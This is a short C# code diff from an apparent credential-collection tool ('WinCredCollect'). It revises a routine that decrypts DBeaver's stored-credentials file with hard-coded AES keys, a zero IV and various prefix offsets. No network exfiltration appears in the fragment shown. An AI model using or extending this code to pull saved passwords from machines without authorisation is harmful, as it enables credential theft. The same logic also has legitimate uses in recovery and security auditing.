@@ -31,16 +31,21 @@ namespace WinCredCollect.Apps
                 var bytes = File.ReadAllBytes(CredPath);
                 string json = null;
                 Exception last = null;
-                var iv = Encoding.UTF8.GetBytes("0000000000000000");
+                var iv = new byte[16]; // zero IV
 
-                // DBeaver uses AES-CBC; key strings are 32 ASCII chars (AES-256) in current builds
-                foreach (var keyStr in new[] { "babb4a9f774ab853c96c2d653e08e01a", "babb4a9f774ab853c96c2d795f0f7c6d" })
+                // DefaultSecureStorage: AES-128-CBC, fixed key (hex), plaintext has 16-byte prefix
+                foreach (var keyHex in new[]
                 {
-                    var k = Encoding.UTF8.GetBytes(keyStr);
+                    "babb4a9f774ab853c96c2d653dfe544a",
+                    "babb4a9f774ab853c96c2d653e08e01a",
+                    "babb4a9f774ab853c96c2d795f0f7c6d"
+                })
+                {
+                    var k = Hex(keyHex);
                     if (k.Length != 16 && k.Length != 24 && k.Length != 32) continue;
-                    foreach (var skip in new[] { 0, 8, 16 })
+                    foreach (var skip in new[] { 0, 16 })
                     {
-                        if (bytes.Length <= skip) continue;
+                        if (bytes.Length <= skip || ((bytes.Length - skip) % 16) != 0) continue;
                         try
                         {
                             using (var aes = Aes.Create())
